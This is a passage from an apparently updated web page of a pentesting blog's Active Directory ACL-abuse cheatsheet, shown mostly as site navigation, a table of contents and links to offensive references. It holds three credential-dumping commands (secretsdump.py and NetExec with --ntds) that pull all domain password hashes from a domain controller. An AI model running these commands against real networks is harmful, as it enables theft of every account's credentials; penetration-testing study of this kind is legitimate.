+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">secretsdump.py dc -k</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nxc smb target -u username -p password --ntds</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nxc smb target --use-kcache --ntds</span><br></pre></td></tr></table></div></figure>
 <h1 id="Resources"><a href="#Resources" class="headerlink" title="Resources"></a>Resources</h1><ul>
 <li><a target="_blank" rel="noopener" href="https://www.thehacker.recipes/ad/movement/dacl/">https://www.thehacker.recipes/ad/movement/dacl/</a></li>
 <li><a target="_blank" rel="noopener" href="https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/acl-abuse">https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/acl-abuse</a></li>
 <li><a target="_blank" rel="noopener" href="https://mayfly277.github.io/posts/GOADv2-pwning-part11/">https://mayfly277.github.io/posts/GOADv2-pwning-part11/</a></li>
 <li><a target="_blank" rel="noopener" href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces">https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces</a></li>
 </ul>
-<nav class="next-reads" aria-label="Further reading"><strong>Further reading</strong><a href="/BloodyAD-Cheatsheet/"><span>BloodyAD Cheatsheet</span><i class="fas fa-arrow-right" aria-hidden="true"></i></a><a href="/Getting-started-with-Sliver-C2/"><span>Getting started with Sliver C2</span><i class="fas fa-arrow-right" aria-hidden="true"></i></a></nav></article><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/active-directory/">active directory</a><a class="post-meta__tags" href="/tags/acl-abuse/">acl abuse</a><a class="post-meta__tags" href="/tags/shadow-credentials/">shadow credentials</a><a class="post-meta__tags" href="/tags/targeted-kerberoasting/">targeted kerberoasting</a><a class="post-meta__tags" href="/tags/rbcd/">rbcd</a><a class="post-meta__tags" href="/tags/dcsync/">dcsync</a></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/Redelegate-Vulnlab/" title="Redelegate - Vulnlab"><img class="cover" src="/img/thumbnails/redelegate-vulnlab.svg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post" loading='lazy'><div class="info"><div class="info-1"><div class="info-item-1">Previous</div><div class="info-item-2">Redelegate - Vulnlab</div></div><div class="info-2"><div class="info-item-1">active directory, mssql, ACLs, delegation</div></div></div></a><a class="pagination-related" href="/Retro2-Vulnlab/" title="Retro2 - Vulnlab"><img class="cover" src="/img/thumbnails/retro2-vulnlab.svg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post" loading='lazy'><div class="info text-right"><div class="info-1"><div class="info-item-1">Next</div><div class="info-item-2">Retro2 - Vulnlab</div></div><div class="info-2"><div class="info-item-1">Pre-Windows 2000 Computers, ACLs, RpcEptMapper registry key exploit</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Contents</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericWrite-on-User"><span class="toc-number">1.</span> <span class="toc-text">GenericWrite on User</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Targeted-Kerberoasting"><span class="toc-number">1.1.</span> <span class="toc-text">Targeted Kerberoasting</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ShadowCredentials"><span class="toc-number">1.2.</span> <span class="toc-text">ShadowCredentials</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericALL"><span class="toc-number">2.</span> <span class="toc-text">GenericALL</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Change-Password"><span class="toc-number">2.1.</span> <span class="toc-text">Change Password</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Add-user-to-a-group"><span class="toc-number">2.2.</span> <span class="toc-text">Add user to a group</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#RBCD"><span class="toc-number">2.3.</span> <span class="toc-text">RBCD</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#GenericALL-on-OU"><span class="toc-number">2.4.</span> <span class="toc-text">GenericALL on OU</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ForceChangePassword"><span class="toc-number">3.</span> <span class="toc-text">ForceChangePassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddMember"><span class="toc-number">4.</span> <span class="toc-text">AddMember</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddSelf"><span class="toc-number">5.</span> <span class="toc-text">AddSelf</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WriteOwner"><span class="toc-number">6.</span> <span class="toc-text">WriteOwner</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WriteSPN"><span class="toc-number">7.</span> <span class="toc-text">WriteSPN</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddKeyCredentialLink"><span class="toc-number">8.</span> <span class="toc-text">AddKeyCredentialLink</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ReadLAPSPassword"><span class="toc-number">9.</span> <span class="toc-text">ReadLAPSPassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ReadGMSAPassword"><span class="toc-number">10.</span> <span class="toc-text">ReadGMSAPassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#DCSync"><span class="toc-number">11.</span> <span class="toc-text">DCSync</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Resources"><span class="toc-number"></span> <span class="toc-text">Resources</span></a></div></div><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/cat.webp" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar" loading='lazy'/></div><div class="author-info-name">serioton</div><div class="author-info-description">cat</div><div class="site-data"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">28</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">84</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">3</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://x.com/seriotonctf"><i class="fab fa-x-twitter"></i><span>Follow on X</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/seriotonctf" target="_blank" title="Github"><i class="fab fa-github"></i></a><a class="social-icon" href="https://x.com/seriotonctf" target="_blank" title="X"><i class="fab fa-x-twitter"></i></a><a class="social-icon" href="/atom.xml" target="_blank" title="RSS"><i class="fas fa-rss"></i></a></div></div><div class="card-widget card-recent-post" data-nosnippet><div class="item-headline"><i class="fas fa-history"></i><span>Recent Posts</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/SugarCrash-Kenolab/" title="SugarCrash - Kenolab"><img src="/img/thumbnails/sugarcrash-kenolab.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="SugarCrash - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/SugarCrash-Kenolab/" title="SugarCrash - Kenolab">SugarCrash - Kenolab</a><time datetime="2026-12-19T21:01:24.000Z" title="Created 2026-12-19 21:01:24">2026-12-19</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/HackTheBox-AD-Machines/" title="HackTheBox AD Machines"><img src="/img/thumbnails/hackthebox-ad-machines.svg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="HackTheBox AD Machines" loading='lazy'/></a><div class="content"><a class="title" href="/HackTheBox-AD-Machines/" title="HackTheBox AD Machines">HackTheBox AD Machines</a><time datetime="2026-12-14T13:51:24.000Z" title="Created 2026-12-14 13:51:24">2026-12-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/TicketTak-Kenolab/" title="TicketTak - Kenolab"><img src="/img/thumbnails/tickettak-kenolab.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="TicketTak - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/TicketTak-Kenolab/" title="TicketTak - Kenolab">TicketTak - Kenolab</a><time datetime="2026-11-18T22:46:47.000Z" title="Created 2026-11-18 22:46:47">2026-11-18</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/GameMaster-Kenolab/" title="GameMaster - Kenolab"><img src="/img/thumbnails/gamemaster-kenolab.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="GameMaster - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/GameMaster-Kenolab/" title="GameMaster - Kenolab">GameMaster - Kenolab</a><time datetime="2026-11-18T22:46:44.000Z" title="Created 2026-11-18 22:46:44">2026-11-18</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" title="AKTIVKATALOG 2 - Hack.lu CTF 2025"><img src="/img/thumbnails/aktivkatalog-2-hack-lu-ctf-2025.svg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="AKTIVKATALOG 2 - Hack.lu CTF 2025" loading='lazy'/></a><div class="content"><a class="title" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" title="AKTIVKATALOG 2 - Hack.lu CTF 2025">AKTIVKATALOG 2 - Hack.lu CTF 2025</a><time datetime="2025-10-20T16:30:27.000Z" title="Created 2025-10-20 16:30:27">2025-10-20</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By serioton</span><span class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 6.3.0</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.2</a></span></div><div class="footer_custom_text">ฅ^•ﻌ•^ฅ</div></div></footer></div><div id="reading-progress" aria-hidden="true"></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Reading Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Toggle Between Light and Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle Between Single-column and Double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="Settings"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table of Contents" aria-controls="card-toc" aria-expanded="false" aria-label="Contents"><i class="fas fa-list-ul"></i><span>Contents</span></button><button id="go-up" type="button" title="Back to Top"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script defer src="/js/utils.js?v=5.7.2"></script><script defer src="/js/main.js?v=5.7.2"></script><script defer src="/vendor/fancybox/fancybox.umd.min.js"></script><script src="/vendor/instantpage/instantpage.min.js" type="module"></script><div class="js-pjax"></div><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">Search</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button" aria-label="Close search"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  Loading Database</span></div><div class="local-search-input"><input aria-label="Search articles and sections" maxlength="80" placeholder="Search articles and sections…" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script defer src="/js/search/local-search.js?v=5.7.2"></script></div></div></body></html>
+
+      </div>
+
+      <footer class="post-foot">
+        
+          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/acl-abuse/">#acl abuse</a></li><li><a href="/tags/shadow-credentials/">#shadow credentials</a></li><li><a href="/tags/targeted-kerberoasting/">#targeted kerberoasting</a></li><li><a href="/tags/rbcd/">#rbcd</a></li><li><a href="/tags/dcsync/">#dcsync</a></li></ul>
+        
+
+        
+          <section class="license">
+            <div class="license-row"><span>Author</span><strong>serioton</strong></div>
+            <div class="license-row"><span>Link</span>
+              <a class="license-link" href="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/">https://seriotonctf.github.io/AD-ACLs-Cheatsheet/</a>
+              <button type="button" class="mini-btn" aria-label="Copy link" data-copy-text="https://seriotonctf.github.io/AD-ACLs-Cheatsheet/" data-done="Copied"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><rect width="14" height="14" x="8" y="8" rx="2" ry="2" /><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2" /></svg><span>Copy link</span></button>
+            </div>
+            <div class="license-row"><span>License</span><p>Shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a> unless noted otherwise.</p></div>
+          </section>
+        
+
+        
+          <nav class="adjacent" aria-label="More posts">
+            
+              <a class="adjacent-link" href="/Redelegate-Vulnlab/" rel="prev" style="--h: 307">
+                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Newer</span>
+                <span class="adjacent-title">Redelegate - Vulnlab</span>
+              </a>
+            
+            
+              <a class="adjacent-link is-next" href="/Retro2-Vulnlab/" rel="next" style="--h: 197">
+                <span class="adjacent-dir">Older <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
+                <span class="adjacent-title">Retro2 - Vulnlab</span>
+              </a>
+            
+          </nav>
+        
+
+        
+          <section class="related">
+            <h2 class="section-label">Keep reading</h2>
+            <div class="related-grid">
+              
+                <a class="related-card" href="/BloodyAD-Cheatsheet/" style="--h: 258">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/bloodyad-cheatsheet.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">BloodyAD Cheatsheet</span>
+                  <time datetime="2024-12-01T20:16:14.000Z">Dec 1, 2024</time>
+                </a>
+              
+                <a class="related-card" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" style="--h: 295">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/aktivkatalog-2-hack-lu-ctf-2025.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">AKTIVKATALOG 2 - Hack.lu CTF 2025</span>
+                  <time datetime="2025-10-20T16:30:27.000Z">Oct 20, 2025</time>
+                </a>
+              
+                <a class="related-card" href="/Redelegate-Vulnlab/" style="--h: 307">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/redelegate-vulnlab.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">Redelegate - Vulnlab</span>
+                  <time datetime="2024-11-24T16:47:11.000Z">Nov 24, 2024</time>
+                </a>
+              
+            </div>
+          </section>
+        
+
+        
+
+      </footer>
+    </div>
+
+    
+      
+      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+      <div class="toc-backdrop" data-toc-close></div>
+      <div class="post-side" id="toc" data-toc-panel>
+        <nav class="toc-box" data-toc aria-label="On this page">
+          <div class="toc-head">
+            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
+            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+          </div>
+          <div class="toc-scroll" data-toc-scroll>
+            <div class="toc-inner" data-toc-inner>
+              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
+              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericWrite-on-User"><span class="toc-text">GenericWrite on User</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Targeted-Kerberoasting"><span class="toc-text">Targeted Kerberoasting</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ShadowCredentials"><span class="toc-text">ShadowCredentials</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#GenericALL"><span class="toc-text">GenericALL</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Change-Password"><span class="toc-text">Change Password</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Add-user-to-a-group"><span class="toc-text">Add user to a group</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#RBCD"><span class="toc-text">RBCD</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#GenericALL-on-OU"><span class="toc-text">GenericALL on OU</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ForceChangePassword"><span class="toc-text">ForceChangePassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddMember"><span class="toc-text">AddMember</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddSelf"><span class="toc-text">AddSelf</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WriteOwner"><span class="toc-text">WriteOwner</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WriteSPN"><span class="toc-text">WriteSPN</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#AddKeyCredentialLink"><span class="toc-text">AddKeyCredentialLink</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ReadLAPSPassword"><span class="toc-text">ReadLAPSPassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ReadGMSAPassword"><span class="toc-text">ReadGMSAPassword</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#DCSync"><span class="toc-text">DCSync</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a>
+            </div>
+          </div>
+        </nav>
+      </div>
+    
+  </div>
+</article>
+
+  </main>
+  
+<footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-brand">
+      
+<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
+  <defs>
+    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="var(--sheen-a)"/>
+      <stop offset=".55" stop-color="var(--sheen-b)"/>
+      <stop offset="1" stop-color="var(--sheen-c)"/>
+    </linearGradient>
+  </defs>
+  <g fill="url(#wing-sheen-f)">
+    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
+    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
+    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
+    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
+  </g>
+  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
+</svg>
+
+      <p>&copy; 2023–2026 serioton</p>
+    </div>
+    
+  </div>
+</footer>
+<button class="to-top" type="button" data-to-top aria-label="Back to top">
+  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
+  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
+</button>
+
+  <div class="search" data-search hidden
+     data-index="/search.json"
+     data-empty="Type to search. Try a title, a tag, or a phrase from a post." data-none="No posts match “{q}”. Check the spelling or try a shorter phrase."
+     data-loading="Loading the index…" data-error="The search index could not be loaded.">
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-label="Search">
+    <div class="search-field">
+      <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
+      <input type="search" role="combobox" aria-expanded="true" aria-label="Search" placeholder="Search posts, tags and pages" autocomplete="off" spellcheck="false"
+             aria-controls="search-results" aria-autocomplete="list" data-search-input>
+      <button type="button" class="search-esc" data-search-close>Esc</button>
+    </div>
+    <div class="search-results" id="search-results" role="listbox" data-search-results>
+      <p class="search-hint">Type to search. Try a title, a tag, or a phrase from a post.</p>
+    </div>
+    <div class="search-foot" aria-hidden="true">
+      <span><kbd>↑</kbd><kbd>↓</kbd> to move</span>
+      <span><kbd>↵</kbd> to open</span>
+      <span><kbd>Esc</kbd> to close</span>
+    </div>
+  </div>
+</div>
+
+  
+<script src="/js/morpho.js" defer></script>
+
+
+
+</body>
+</html>
